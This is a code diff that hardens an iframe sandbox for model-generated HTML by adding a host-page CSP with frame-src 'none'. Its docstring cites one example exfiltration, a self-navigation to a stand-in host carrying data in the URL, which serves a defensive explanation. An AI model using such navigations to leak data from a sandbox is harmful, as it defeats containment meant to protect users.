@@ -8,7 +8,10 @@ Model-written HTML never enters the host page. It goes in an iframe with:
 2. A Content-Security-Policy ``<meta>`` injected as the very first thing in the document,
    so generated markup cannot place anything before it (see ``inject_csp``): no network (``default-src
    'none'``), inline script and style only, images from ``data:`` only.
-3. One message shape out. The frame reports user actions with
+3. ``frame-src 'none'`` on the **host** page (``HOST_PAGE_CSP``). Nothing inside the frame can
+   stop the frame from navigating itself, for example ``location = 'https://x/?data'``, which
+   would carry data out despite item 2. Only the embedding page's policy can refuse that.
+4. One message shape out. The frame reports user actions with
    ``parent.postMessage({"type": "genux:event", "action": <str>, "payload": <object>}, "*")``.
    The host validates the shape and the action name, and ignores everything else.
 """
@@ -21,6 +24,12 @@ import re
 from typing import Any
 
 CSP = "default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:; form-action 'none'; base-uri 'none'"
+# The policy for a page that embeds a generated frame. A page that also talks to its own server
+# adds "connect-src 'self'". The srcdoc frame inherits this and then tightens it with CSP above.
+HOST_PAGE_CSP = (
+    "default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:; "
+    "frame-src 'none'; base-uri 'none'; form-action 'none'"
+)
 IFRAME_SANDBOX = "allow-scripts"
 MESSAGE_TYPE = "genux:event"
 MAX_PAYLOAD_BYTES = 2000
@@ -52,7 +61,7 @@ def inject_csp(document: str) -> str:
 
 
 def sandbox_iframe(document: str, title: str = "generated view", height: int = 260) -> str:
-    """Return the iframe element for ``document``. Output is safe to place in the host page."""
+    """Return the iframe element for ``document``. The page it goes in must apply ``HOST_PAGE_CSP``."""
     srcdoc = html.escape(inject_csp(document), quote=True)
     return (
         f'<iframe class="genux-sandbox" title="{html.escape(title, quote=True)}" '
